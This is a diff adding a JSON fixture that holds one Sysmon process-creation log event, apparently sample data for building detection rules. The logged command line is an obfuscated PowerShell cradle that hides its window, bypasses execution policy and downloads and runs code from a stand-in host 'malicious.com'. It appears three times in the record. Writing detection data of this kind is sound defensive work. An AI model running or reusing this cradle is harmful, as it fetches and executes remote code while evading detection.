@@ -1,0 +1,23 @@
+[{
+  "TenantId": "54b708be-a187-41a9-bb08-c8f8d95d5e2f",
+  "SourceSystem": "OpsManager",
+  "TimeGenerated": "2025-02-24T14:25:02.2057707Z",
+  "Source": "Microsoft-Windows-Sysmon",
+  "EventLog": "Microsoft-Windows-Sysmon/Operational",
+  "Computer": "dc1-mon",
+  "EventLevel": 4,
+  "EventLevelName": "Information",
+  "ParameterXml": "<Param>-</Param><Param>2025-02-24 14:25:02.199</Param><Param>{3d7a6f6f-813e-67bc-9a01-000000000400}</Param><Param>2456</Param><Param>C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe</Param><Param>10.0.19041.1</Param><Param>Windows PowerShell</Param><Param>Microsoft Windows PowerShell</Param><Param>Microsoft Corporation</Param><Param>PowerShell.EXE</Param><Param>po%w%er^sh^ell.exe -w^in^do^wstyle h`i`d`d`e`n -ex^ec bypass -c \"I`E`X (New-Object Net.WebClient).DownloadString('http://malicious.com/payload')\"</Param><Param>C:\\Windows\\system32\\</Param><Param>WORKSTATION\\user01</Param><Param>{3d7a6f6f-804b-67bc-e703-000000000000}</Param><Param>0x3e7</Param><Param>1</Param><Param>High</Param><Param>MD5=04029E121A0CFA5991749937DD22A1D9,SHA256=908B64B1971A979C7E3E8CE4621945CBA84854CB98D76367B791A6E22B5F6D53,IMPHASH=F34D5F2D4577ED6D9CEEC516C1F5A744</Param><Param>{3d7a6f6f-813e-67bc-1234-000000000200}</Param><Param>1844</Param><Param>C:\\Windows\\System32\\cmd.exe</Param><Param>cmd.exe /c malicious.bat</Param><Param>WORKSTATION\\user01</Param>",
+  "EventData": "<DataItem Type=\"System.XmlData\" time=\"2025-02-24T14:25:02.205770700Z\" sourceHealthServiceId=\"1f1a93bd-0db8-40a2-87fb-7c7c5393226e\"><EventData xmlns=\"http://schemas.microsoft.com/win/2004/08/events/event\"><Data Name=\"RuleName\">-</Data><Data Name=\"UtcTime\">2025-02-24 14:25:02.199</Data><Data Name=\"ProcessGuid\">{3d7a6f6f-813e-67bc-9a01-000000000400}</Data><Data Name=\"ProcessId\">2456</Data><Data Name=\"Image\">C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe</Data><Data Name=\"FileVersion\">10.0.19041.1</Data><Data Name=\"Description\">Windows PowerShell</Data><Data Name=\"Product\">Microsoft Windows PowerShell</Data><Data Name=\"Company\">Microsoft Corporation</Data><Data Name=\"OriginalFileName\">PowerShell.EXE</Data><Data Name=\"CommandLine\">po%w%er^sh^ell.exe -w^in^do^wstyle h`i`d`d`e`n -ex^ec bypass -c \"I`E`X (New-Object Net.WebClient).DownloadString('http://malicious.com/payload')\"</Data><Data Name=\"CurrentDirectory\">C:\\Windows\\system32\\</Data><Data Name=\"User\">WORKSTATION\\user01</Data><Data Name=\"LogonGuid\">{3d7a6f6f-804b-67bc-e703-000000000000}</Data><Data Name=\"LogonId\">0x3e7</Data><Data Name=\"TerminalSessionId\">1</Data><Data Name=\"IntegrityLevel\">High</Data><Data Name=\"Hashes\">MD5=04029E121A0CFA5991749937DD22A1D9,SHA256=908B64B1971A979C7E3E8CE4621945CBA84854CB98D76367B791A6E22B5F6D53,IMPHASH=F34D5F2D4577ED6D9CEEC516C1F5A744</Data><Data Name=\"ParentProcessGuid\">{3d7a6f6f-813e-67bc-1234-000000000200}</Data><Data Name=\"ParentProcessId\">1844</Data><Data Name=\"ParentImage\">C:\\Windows\\System32\\cmd.exe</Data><Data Name=\"ParentCommandLine\">cmd.exe /c malicious.bat</Data><Data Name=\"ParentUser\">WORKSTATION\\user01</Data></EventData></DataItem>",
+  "EventID": 1,
+  "RenderedDescription": "Process Create: RuleName: - UtcTime: 2025-02-24 14:25:02.199 ProcessGuid: {3d7a6f6f-813e-67bc-9a01-000000000400} ProcessId: 2456 Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe FileVersion: 10.0.19041.1 Description: Windows PowerShell Product: Microsoft Windows PowerShell Company: Microsoft Corporation OriginalFileName: PowerShell.EXE CommandLine: po%w%er^sh^ell.exe -w^in^do^wstyle h`i`d`d`e`n -ex^ec bypass -c \"I`E`X (New-Object Net.WebClient).DownloadString('http://malicious.com/payload')\" CurrentDirectory: C:\\Windows\\system32\\ User: WORKSTATION\\user01 LogonGuid: {3d7a6f6f-804b-67bc-e703-000000000000} LogonId: 0x3E7 TerminalSessionId: 1 IntegrityLevel: High Hashes: MD5=04029E121A0CFA5991749937DD22A1D9,SHA256=908B64B1971A979C7E3E8CE4621945CBA84854CB98D76367B791A6E22B5F6D53,IMPHASH=F34D5F2D4577ED6D9CEEC516C1F5A744 ParentProcessGuid: {3d7a6f6f-813e-67bc-1234-000000000200} ParentProcessId: 1844 ParentImage: C:\\Windows\\System32\\cmd.exe ParentCommandLine: cmd.exe /c malicious.bat ParentUser: WORKSTATION\\user01",
+  "AzureDeploymentID": "",
+  "Role": "",
+  "EventCategory": 1,
+  "UserName": "S-1-5-21-123456789-123456789-123456789-1001",
+  "Message": "",
+  "MG": "00000000-0000-0000-0000-000000000001",
+  "ManagementGroupName": "AOI-54b708be-a187-41a9-bb08-c8f8d95d5e2f",
+  "Type": "Event",
+  "_ResourceId": "/subscriptions/562db19c-f304-45df-8cc6-e93f7daed8cb/resourcegroups/purplecloud-00o69/providers/microsoft.compute/virtualmachines/dc1"
+}]
